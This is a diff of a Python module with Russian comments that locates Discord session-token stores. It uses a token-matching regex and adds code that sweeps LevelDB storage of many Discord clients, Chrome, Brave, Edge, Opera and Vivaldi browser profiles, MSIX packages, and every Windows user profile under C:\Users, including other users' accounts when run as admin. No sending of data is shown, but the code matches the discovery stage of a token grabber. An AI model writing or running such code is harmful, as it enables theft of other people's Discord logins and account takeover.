@@ -63,12 +63,48 @@ SLEEP_BIN = shutil.which("sleep") or "/usr/bin/sleep"  # Linux: путь к slee
 TOKEN_RE = re.compile(rb"([MNO][A-Za-z0-9_\-]{23,}\.[A-Za-z0-9_\-]{6}\.[A-Za-z0-9_\-]{27,})")
 
 
-# Имена папок клиентов: официальный Discord (+Canary/PTB), Vesktop, Equicord.
+# Имена папок клиентов: официальный Discord (+Canary/PTB), Vesktop, Equicord,
+# WebCord, Goofcord, ArmCord (все — Electron-обёртки Discord).
 _FLAVOURS = ("discord", "Discord", "DiscordCanary", "discord-canary",
              "DiscordPTB", "discordptb", "vesktop", "Vesktop",
-             "equicord", "Equicord")
+             "equicord", "Equicord", "webcord", "WebCord",
+             "goofcord", "Goofcord", "armcord", "ArmCord")
 # На Windows регистр не важен — берём по одному варианту каждого клиента.
-_FLAVOURS_WIN = ("discord", "DiscordCanary", "DiscordPTB", "Vesktop", "Equicord")
+_FLAVOURS_WIN = ("discord", "DiscordCanary", "DiscordPTB", "Vesktop",
+                 "Equicord", "WebCord", "Goofcord", "ArmCord")
+# Браузеры: веб-сессия Discord лежит в <профиль>/Local Storage/leveldb профиля
+# Default/Profile* внутри User Data; сам профиль добавляется в кандидаты ниже.
+_BROWSERS_WIN = (r"Google\Chrome\User Data", r"Google\Chrome Beta\User Data",
+                 r"Chromium\User Data", r"BraveSoftware\Brave-Browser\User Data",
+                 r"Microsoft\Edge\User Data")
+_BROWSERS_LINUX = ("google-chrome", "google-chrome-beta", "chromium",
+                   "BraveSoftware/Brave-Browser", "microsoft-edge", "opera",
+                   "vivaldi")
+_BROWSERS_MAC = ("Google/Chrome", "Google/Chrome Canary", "Chromium",
+                 "BraveSoftware/Brave-Browser", "Microsoft Edge", "Opera",
+                 "Vivaldi")
+
+
+def _scan_leveldb_dirs(config_dir: Path) -> list[Path]:
+    """Любые подпапки конфига с Local Storage/leveldb внутри (или уровнем глубже —
+    браузерные профили Default/Profile*). Ловит кастомных Electron-клиентов,
+    которых нет в _FLAVOURS. Сканируются только прямые подпапки."""
+    out: list[Path] = []
+    try:
+        entries = sorted(config_dir.iterdir())
+    except OSError:
+        return out
+    for entry in entries:
+        if not entry.is_dir():
+            continue
+        direct = entry / "Local Storage/leveldb"
+        if direct.is_dir():
+            out.append(direct)
+        try:
+            out += sorted(entry.glob("*/Local Storage/leveldb"))
+        except OSError:
+            pass
+    return out
 
 
 def _leveldb_under(root: Path) -> list[Path]:
@@ -90,11 +126,14 @@ def discord_candidates(custom: str | Path | None = None) -> list[Path]:
     """Все места, где может лежать Local Storage/leveldb сессии Discord.
 
     Порядок: --discord-path / DISCORD_PATH, затем стандартные пути ОС:
-    Windows — %LOCALAPPDATA%/%APPDATA% и все профили C:\\Users\\* (Discord
-    найдётся, даже если скрипт запущен не от того пользователя, напр.
-    из-под админа); Linux — $XDG_CONFIG_HOME или ~/.config, Flatpak и Snap;
+    Windows — %APPDATA%/%LOCALAPPDATA% (Roaming важнее: там leveldb), все
+    профили C:\\Users\\*, MSIX-пакеты (Packages/*/LocalCache/Roaming) и
+    профили браузеров; Linux — $XDG_CONFIG_HOME или ~/.config, Flatpak и Snap;
     macOS — ~/Library/Application Support. Везде проверяются официальный
-    клиент, Canary/PTB, Vesktop и Equicord.
+    клиент, Canary/PTB, Vesktop, Equicord, WebCord, Goofcord и ArmCord,
+    плюс generic-скан подпапок конфига на любой другой Electron-клиент.
+    Гарантии на произвольные portable/кастомные userData нет — для них
+    остаётся ручной --discord-path.
     """
     roots: list[Path] = []
     custom = custom or os.environ.get("DISCORD_PATH") or os.environ.get("DISCORD_DIR")
@@ -102,34 +141,54 @@ def discord_candidates(custom: str | Path | None = None) -> list[Path]:
         roots.append(Path(custom).expanduser())
     home = Path.home()
     if os.name == "nt":
-        bases: list[Path] = []
-        for var in ("APPDATA", "LOCALAPPDATA"):  # Roaming важнее: там leveldb
-            if os.environ.get(var):
-                bases.append(Path(os.environ[var]))
+        roaming: list[Path] = []
+        local: list[Path] = []
+        if os.environ.get("APPDATA"):
+            roaming.append(Path(os.environ["APPDATA"]))
+        if os.environ.get("LOCALAPPDATA"):
+            local.append(Path(os.environ["LOCALAPPDATA"]))
         users = Path(os.environ.get("SystemDrive", "C:") + r"\Users")
         if users.is_dir():
             for profile in sorted(users.iterdir()):
-                bases += [profile / r"AppData\Roaming", profile / r"AppData\Local"]
-        for base in bases:
+                roaming.append(profile / r"AppData\Roaming")
+                local.append(profile / r"AppData\Local")
+        # MSIX/Store-версии: %LOCALAPPDATA%\Packages\<pkg>\LocalCache\Roaming\<клиент>
+        for base in list(local):
+            try:
+                roaming += sorted(base.glob(r"Packages\*\LocalCache\Roaming"))
+            except OSError:
+                pass
+        browsers = [base / b for base in local for b in _BROWSERS_WIN]
+        for base in roaming + local + browsers:
             roots += [base / f for f in _FLAVOURS_WIN]
+        for base in roaming + browsers:  # generic-скан: любой Electron-клиент/браузер
+            roots += _scan_leveldb_dirs(base)
     elif sys.platform == "darwin":
         support = home / "Library/Application Support"
         roots += [support / f for f in _FLAVOURS_WIN]
+        roots += _scan_leveldb_dirs(support)
+        for b in _BROWSERS_MAC:
+            roots += _scan_leveldb_dirs(support / b)
     else:  # Linux и прочие *nix
         config_home = Path(os.environ.get("XDG_CONFIG_HOME") or home / ".config")
         roots += [config_home / f for f in _FLAVOURS]
+        roots += _scan_leveldb_dirs(config_home)
+        for b in _BROWSERS_LINUX:
+            roots += _scan_leveldb_dirs(config_home / b)
         # Flatpak: ~/.var/app/<id>/config/<клиент> (Discord, Vesktop, Equicord...)
         flatpak = home / ".var/app"
         if flatpak.is_dir():
             for app in sorted(flatpak.iterdir()):
-                roots += [app / "config" / f for f in _FLAVOURS
-                          if (app / "config" / f).is_dir()]
+                cfg = app / "config"
+                roots += [cfg / f for f in _FLAVOURS if (cfg / f).is_dir()]
+                roots += _scan_leveldb_dirs(cfg)
         # Snap: ~/snap/<id>/current/.config/<клиент>
         snap = home / "snap"
         if snap.is_dir():
             for app in sorted(snap.iterdir()):
-                roots += [app / "current/.config" / f for f in _FLAVOURS
-                          if (app / "current/.config" / f).is_dir()]
+                cfg = app / "current/.config"
+                roots += [cfg / f for f in _FLAVOURS if (cfg / f).is_dir()]
+                roots += _scan_leveldb_dirs(cfg)
     seen: set[str] = set()
     result: list[Path] = []
     for root in roots if roots else []:
